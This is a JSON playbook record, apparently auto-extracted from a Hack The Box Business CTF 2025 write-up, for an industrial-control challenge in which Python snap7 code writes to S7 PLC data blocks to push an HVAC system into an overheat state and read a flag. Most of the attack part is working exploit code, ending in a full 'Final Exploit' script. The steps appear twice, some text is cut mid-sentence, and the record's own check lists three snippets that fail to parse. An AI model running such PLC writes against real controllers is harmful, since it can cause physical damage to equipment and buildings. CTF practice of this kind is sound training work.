@@ -1,0 +1,333 @@
+{
+  "id": "hackthebox-business-ctf-2025-535ca89785bf",
+  "technique_id": "TECH-F6289751B3956F7A",
+  "name": "Synopsis (!)",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "general",
+  "platform": "Business CTF 2025",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Heat Plan 09th April 2025 Prepared By: r3dsh3rl0ck Challenge Author(s): r3dsh3rl0ck Difficulty: Easy",
+  "concept": "Heat Plan 09th April 2025 Prepared By: r3dsh3rl0ck Challenge Author(s): r3dsh3rl0ck Difficulty: Easy",
+  "objective": "Reproduce the documented solution for Synopsis (!) and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Basic knowledge of S7 read/write operations",
+    "Familiarity with Python and snap7 library",
+    "Understanding of PLC data block manipulations"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "DB{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "hackthebox/business-ctf-2025",
+    "url": "https://github.com/hackthebox/business-ctf-2025/blob/2fe100549cd0f344d2fd4bb055fb4df0679aecec/ics/heatplan/README.md",
+    "author": "hackthebox",
+    "license": "not stated",
+    "path": "ics/heatplan/README.md",
+    "commit": "2fe100549cd0f344d2fd4bb055fb4df0679aecec",
+    "retrieved_at": "2026-11-27T10:06:19.250269+00:00",
+    "content_sha256": "038af841af1616c9bb579203730e452fb4551001d0a74088dfef4113c8bf5a20",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "74156e22eac1d146f47b687bfc85f77d0cbc8b6044afa12829104361bb124aac",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 7,
+      "passed": 4,
+      "failed": 3,
+      "skipped": 0,
+      "failures": [
+        {
+          "step": 3,
+          "kind": "python",
+          "error": "python: SyntaxError: invalid syntax. Perhaps you forgot a comma? (<step-3>, line 3)"
+        },
+        {
+          "step": 5,
+          "kind": "python",
+          "error": "python: IndentationError: unexpected indent (<step-5>, line 3)"
+        },
+        {
+          "step": 6,
+          "kind": "python",
+          "error": "python: IndentationError: unexpected indent (<step-6>, line 3)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/hackthebox/business-ctf-2025/blob/2fe100549cd0f344d2fd4bb055fb4df0679aecec/ics/heatplan/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/hackthebox/business-ctf-2025/blob/2fe100549cd0f344d2fd4bb055fb4df0679aecec/ics/heatplan/README.md"
+  ],
+  "source_repository": "hackthebox/business-ctf-2025",
+  "author": "hackthebox",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 4/7 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T10:06:19.250324+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Synopsis (!)",
+      "general",
+      "Business CTF 2025"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "initial-read-command",
+      "phase": "analysis",
+      "title": "Initial read command",
+      "action": "We craft a simple client to connect to the PLC and read the initial states of DB1 through DB5. Each DB has a fixed size of 50 or 100 bytes, so we’ll read the full size to map the layout. Let's assume the DBs have are 50 bytes long. Below is the read function and the result. From the result we can observer all the data those 5 DBs are holding. Our goal is to set FAN:99%, COOL:10%, HEAT:ON, and TARGET-TEMP:50C.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "def read(db_num, offset, size):\n\n    try:\n\n        data = client.db_read(db_num, offset, size)\n\n        text = data.decode('utf-8', errors='ignore').rstrip('\\x00')\n\n        print(f\"<REDACTED_FLAG> [offset {offset}, size {size}]: {text}\")\n\n        return text\n\n    except Exception as e:\n\n        print(f\"Error reading <REDACTED_FLAG>: {e}\")\n\n        return None\n\nread(1, 0, 50)  # DB1\nread(2, 0, 50)  # DB2\nread(3, 0, 50)  # DB3\nread(4, 0, 50)  # DB4\nread(5, 0, 50)  # DB5",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Write Attempt",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "write-attempt",
+      "phase": "analysis",
+      "title": "Write Attempt",
+      "action": "Let’s try writing TARGET-TEMP:50C first, assuming it’s at offset 0 in DB1. If we read the logs from DB4 we can observe that a DB BROKEN error occured.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "def write(db_num, offset, value):\n\n    value_bytes = value.encode('utf-8')\n\n    max_size = 50 - offset\n\n    if len(value_bytes) > max_size:\n\n        print(f\"Warning: Value '{value}' truncated to {max_size} bytes\")\n\n        value_bytes = value_bytes[:max_size]\n\n    \n\n    try:\n\n        client.db_write(db_num, offset, value_bytes)\n\n        print(f\"Wrote '{value}' to <REDACTED_FLAG> at offset {offset}\")\n\n    except Exception as e:\n\n        print(f\"Error writing to <REDACTED_FLAG>: {e}\")\n\n# main.....\nwrite(1, 0, \"TARGET-TEMP:50C\")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Testing Unauthorized Writes",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "write-attempt-command-2",
+      "phase": "analysis",
+      "title": "Write Attempt (command 2)",
+      "action": "Let’s try writing TARGET-TEMP:50C first, assuming it’s at offset 0 in DB1. If we read the logs from DB4 we can observe that a DB BROKEN error occured.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "read(4, 0, 50)\n\nDB4 [offset 0, size 50]: STATE:RUNNING ERR:0 LOG:DB BROKEN",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Testing Unauthorized Writes",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "testing-unauthorized-writes",
+      "phase": "analysis",
+      "title": "Testing Unauthorized Writes",
+      "action": "Let’s test by modifying SETPOINT in DB1, which isn’t part of our required changes.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "write(1, 16, \"SETPOINT:23C\")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Mapping Offsets",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "mapping-offsets",
+      "phase": "analysis",
+      "title": "Mapping Offsets",
+      "action": "To proceed, we need precise offsets for each value. From the bound check we can assume that the target temprature can't be larger than the MAX temp so we should modify this field first. MAX:30C (29-35, 7 bytes) TARGET-TEMP:20C (0-14, 15 bytes) DB2: FAN:50% (0-6, 7 bytes). DB3: COOL:75% (8-15, 8 bytes). DB5: HEAT:OFF (0-7, 8 bytes). We can automate the process by writing an exploit script as shown below. The server confirms the overheat condition is met, and the logs are updated. The server now i",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "print(\"\\nExecuting overheat sequence:\")\n\n    write(1, 29, \"MAX:65\")       \n\n    time.sleep(1)                 \n\n    write(2, 0, \"FAN:99%\")      \n\n    time.sleep(1)\n\n    write(3, 8, \"COOL:10%\")       \n\n    time.sleep(1)\n\n    write(5, 0, \"HEAT:ON \")      \n\n    time.sleep(1)\n\n    write(1, 0, \"TARGET-TEMP:50C\")              \n\n    time.sleep(5)",
+      "language": "python",
+      "tool": "",
+      "expected": "shown below.",
+      "next_step": "Final Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "mapping-offsets-command-2",
+      "phase": "analysis",
+      "title": "Mapping Offsets (command 2)",
+      "action": "To proceed, we need precise offsets for each value. From the bound check we can assume that the target temprature can't be larger than the MAX temp so we should modify this field first. MAX:30C (29-35, 7 bytes) TARGET-TEMP:20C (0-14, 15 bytes) DB2: FAN:50% (0-6, 7 bytes). DB3: COOL:75% (8-15, 8 bytes). DB5: HEAT:OFF (0-7, 8 bytes). We can automate the process by writing an exploit script as shown below. The server confirms the overheat condition is met, and the logs are updated. The server now i",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "print(\"\\nReading states:\")\n\n    read(1, 0, size)  # DB1 full\n\n    read(2, 0, size)  # DB2 full\n\n    read(3, 0, size)  # DB3 full\n\n    read(4, 0, 100)  # DB4 full FLAG :)\n\n    read(5, 0, size)  # DB5 full",
+      "language": "python",
+      "tool": "",
+      "expected": "shown below.",
+      "next_step": "Final Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "final-exploit",
+      "phase": "exploitation",
+      "title": "Final Exploit",
+      "action": "Here’s the full exploit script that ties it all together:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import snap7\n\nimport time\n\ndef read(db_num, offset, size):\n\n    try:\n\n        data = client.db_read(db_num, offset, size)\n\n        text = data.decode('utf-8', errors='ignore').rstrip('\\x00')\n\n        print(f\"<REDACTED_FLAG> [offset {offset}, size {size}]: {text}\")\n\n        return text\n\n    except Exception as e:\n\n        print(f\"Error reading <REDACTED_FLAG>: {e}\")\n\n        return None\n\ndef write(db_num, offset, value):\n\n    value_bytes = value.encode('utf-8')\n\n    max_size = 50 - offset\n\n    if len(value_bytes) > max_size:\n\n        print(f\"Warning: Value '{value}' truncated to {max_size} bytes\")\n\n        value_bytes = value_bytes[:max_size]\n\n    \n\n    try:\n\n        client.db_write(db_num, offset, value_bytes)\n\n        print(f\"Wrote '{value}' to <REDACTED_FLAG> at offset {offset}\")\n\n    except Exception as e:\n\n        print(f\"Error writing to <REDACTED_FLAG>: {e}\")\n\n# Connect to VHX-3000 server\n\nclient = snap7.client.Client()\n\ntry:\n\n    client.connect(\"{target_ip}\", 0, 1, 1338) # IP of the server and port\n\n    if not client.get_connected():\n\n        print(\"Connection to VHX-3000 failed\")\n\n        exit(1)\n\n    print(\"Connected to VHX-3000 HVAC Server.\")\n\nexcept Exception as e:\n\n    print(f\"Connection error: {e}\")\n\n    exit(1)\n\n# Exploit sequence\n\ndef exploit():\n\n    print(\"\\n=== Exploiting VHX-3000 HVAC System ===\")\n\n    size = 50\n\n    print(\"\\nReading initial states:\")\n\n    read(1, 0, size)  \n\n    read(2, 0, size)  \n\n    read(3, 0, size)  \n\n    read(4, 0, size)  \n\n    read(5, 0, size)  \n\n    # Step 2: Execute writes in order\n\n    print(\"\\nExecuting overheat sequence:\")\n\n    write(1, 29, \"MAX:65\")       \n\n    time.sleep(1)                 \n\n    write(2, 0, \"FAN:99%\")      \n\n    time.sleep(1)\n\n    write(3, 8, \"COOL:10%\")       \n\n    time.sleep(1)\n\n    write(5, 0, \"HEAT:ON \")      \n\n    time.sleep(1)\n\n    write(1, 0, \"TARGET-TEMP:50C\")              \n\n    time.sleep(5)\n\n    print(\"\\nReading states:\")\n\n    read(1, 0, size)  # DB1 full\n\n    read(2, 0, size)  # DB2 full\n\n    read(3, 0, size)  # DB3 full\n\n    read(4, 0, 100)  # DB4 full FLAG :)\n\n    read(5, 0, size)  # DB5 full\n\nif __name__ == \"__main__\":\n\n    exploit()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "initial-read-command",
+      "phase": "analysis",
+      "title": "Initial read command",
+      "action": "We craft a simple client to connect to the PLC and read the initial states of DB1 through DB5. Each DB has a fixed size of 50 or 100 bytes, so we’ll read the full size to map the layout. Let's assume the DBs have are 50 bytes long. Below is the read function and the result. From the result we can observer all the data those 5 DBs are holding. Our goal is to set FAN:99%, COOL:10%, HEAT:ON, and TARGET-TEMP:50C.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "def read(db_num, offset, size):\n\n    try:\n\n        data = client.db_read(db_num, offset, size)\n\n        text = data.decode('utf-8', errors='ignore').rstrip('\\x00')\n\n        print(f\"<REDACTED_FLAG> [offset {offset}, size {size}]: {text}\")\n\n        return text\n\n    except Exception as e:\n\n        print(f\"Error reading <REDACTED_FLAG>: {e}\")\n\n        return None\n\nread(1, 0, 50)  # DB1\nread(2, 0, 50)  # DB2\nread(3, 0, 50)  # DB3\nread(4, 0, 50)  # DB4\nread(5, 0, 50)  # DB5",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Write Attempt",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "write-attempt",
+      "phase": "analysis",
+      "title": "Write Attempt",
+      "action": "Let’s try writing TARGET-TEMP:50C first, assuming it’s at offset 0 in DB1. If we read the logs from DB4 we can observe that a DB BROKEN error occured.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "def write(db_num, offset, value):\n\n    value_bytes = value.encode('utf-8')\n\n    max_size = 50 - offset\n\n    if len(value_bytes) > max_size:\n\n        print(f\"Warning: Value '{value}' truncated to {max_size} bytes\")\n\n        value_bytes = value_bytes[:max_size]\n\n    \n\n    try:\n\n        client.db_write(db_num, offset, value_bytes)\n\n        print(f\"Wrote '{value}' to <REDACTED_FLAG> at offset {offset}\")\n\n    except Exception as e:\n\n        print(f\"Error writing to <REDACTED_FLAG>: {e}\")\n\n# main.....\nwrite(1, 0, \"TARGET-TEMP:50C\")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Testing Unauthorized Writes",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "write-attempt-command-2",
+      "phase": "analysis",
+      "title": "Write Attempt (command 2)",
+      "action": "Let’s try writing TARGET-TEMP:50C first, assuming it’s at offset 0 in DB1. If we read the logs from DB4 we can observe that a DB BROKEN error occured.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "read(4, 0, 50)\n\nDB4 [offset 0, size 50]: STATE:RUNNING ERR:0 LOG:DB BROKEN",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Testing Unauthorized Writes",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "testing-unauthorized-writes",
+      "phase": "analysis",
+      "title": "Testing Unauthorized Writes",
+      "action": "Let’s test by modifying SETPOINT in DB1, which isn’t part of our required changes.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "write(1, 16, \"SETPOINT:23C\")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Mapping Offsets",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "mapping-offsets",
+      "phase": "analysis",
+      "title": "Mapping Offsets",
+      "action": "To proceed, we need precise offsets for each value. From the bound check we can assume that the target temprature can't be larger than the MAX temp so we should modify this field first. MAX:30C (29-35, 7 bytes) TARGET-TEMP:20C (0-14, 15 bytes) DB2: FAN:50% (0-6, 7 bytes). DB3: COOL:75% (8-15, 8 bytes). DB5: HEAT:OFF (0-7, 8 bytes). We can automate the process by writing an exploit script as shown below. The server confirms the overheat condition is met, and the logs are updated. The server now i",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "print(\"\\nExecuting overheat sequence:\")\n\n    write(1, 29, \"MAX:65\")       \n\n    time.sleep(1)                 \n\n    write(2, 0, \"FAN:99%\")      \n\n    time.sleep(1)\n\n    write(3, 8, \"COOL:10%\")       \n\n    time.sleep(1)\n\n    write(5, 0, \"HEAT:ON \")      \n\n    time.sleep(1)\n\n    write(1, 0, \"TARGET-TEMP:50C\")              \n\n    time.sleep(5)",
+      "language": "python",
+      "tool": "",
+      "expected": "shown below.",
+      "next_step": "Final Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "mapping-offsets-command-2",
+      "phase": "analysis",
+      "title": "Mapping Offsets (command 2)",
+      "action": "To proceed, we need precise offsets for each value. From the bound check we can assume that the target temprature can't be larger than the MAX temp so we should modify this field first. MAX:30C (29-35, 7 bytes) TARGET-TEMP:20C (0-14, 15 bytes) DB2: FAN:50% (0-6, 7 bytes). DB3: COOL:75% (8-15, 8 bytes). DB5: HEAT:OFF (0-7, 8 bytes). We can automate the process by writing an exploit script as shown below. The server confirms the overheat condition is met, and the logs are updated. The server now i",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "print(\"\\nReading states:\")\n\n    read(1, 0, size)  # DB1 full\n\n    read(2, 0, size)  # DB2 full\n\n    read(3, 0, size)  # DB3 full\n\n    read(4, 0, 100)  # DB4 full FLAG :)\n\n    read(5, 0, size)  # DB5 full",
+      "language": "python",
+      "tool": "",
+      "expected": "shown below.",
+      "next_step": "Final Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "final-exploit",
+      "phase": "exploitation",
+      "title": "Final Exploit",
+      "action": "Here’s the full exploit script that ties it all together:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import snap7\n\nimport time\n\ndef read(db_num, offset, size):\n\n    try:\n\n        data = client.db_read(db_num, offset, size)\n\n        text = data.decode('utf-8', errors='ignore').rstrip('\\x00')\n\n        print(f\"<REDACTED_FLAG> [offset {offset}, size {size}]: {text}\")\n\n        return text\n\n    except Exception as e:\n\n        print(f\"Error reading <REDACTED_FLAG>: {e}\")\n\n        return None\n\ndef write(db_num, offset, value):\n\n    value_bytes = value.encode('utf-8')\n\n    max_size = 50 - offset\n\n    if len(value_bytes) > max_size:\n\n        print(f\"Warning: Value '{value}' truncated to {max_size} bytes\")\n\n        value_bytes = value_bytes[:max_size]\n\n    \n\n    try:\n\n        client.db_write(db_num, offset, value_bytes)\n\n        print(f\"Wrote '{value}' to <REDACTED_FLAG> at offset {offset}\")\n\n    except Exception as e:\n\n        print(f\"Error writing to <REDACTED_FLAG>: {e}\")\n\n# Connect to VHX-3000 server\n\nclient = snap7.client.Client()\n\ntry:\n\n    client.connect(\"{target_ip}\", 0, 1, 1338) # IP of the server and port\n\n    if not client.get_connected():\n\n        print(\"Connection to VHX-3000 failed\")\n\n        exit(1)\n\n    print(\"Connected to VHX-3000 HVAC Server.\")\n\nexcept Exception as e:\n\n    print(f\"Connection error: {e}\")\n\n    exit(1)\n\n# Exploit sequence\n\ndef exploit():\n\n    print(\"\\n=== Exploiting VHX-3000 HVAC System ===\")\n\n    size = 50\n\n    print(\"\\nReading initial states:\")\n\n    read(1, 0, size)  \n\n    read(2, 0, size)  \n\n    read(3, 0, size)  \n\n    read(4, 0, size)  \n\n    read(5, 0, size)  \n\n    # Step 2: Execute writes in order\n\n    print(\"\\nExecuting overheat sequence:\")\n\n    write(1, 29, \"MAX:65\")       \n\n    time.sleep(1)                 \n\n    write(2, 0, \"FAN:99%\")      \n\n    time.sleep(1)\n\n    write(3, 8, \"COOL:10%\")       \n\n    time.sleep(1)\n\n    write(5, 0, \"HEAT:ON \")      \n\n    time.sleep(1)\n\n    write(1, 0, \"TARGET-TEMP:50C\")              \n\n    time.sleep(5)\n\n    print(\"\\nReading states:\")\n\n    read(1, 0, size)  # DB1 full\n\n    read(2, 0, size)  # DB2 full\n\n    read(3, 0, size)  # DB3 full\n\n    read(4, 0, 100)  # DB4 full FLAG :)\n\n    read(5, 0, size)  # DB5 full\n\nif __name__ == \"__main__\":\n\n    exploit()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T10:06:20.187177+00:00",
+  "updated_at": "2026-11-27T10:06:20.187190+00:00"
+}
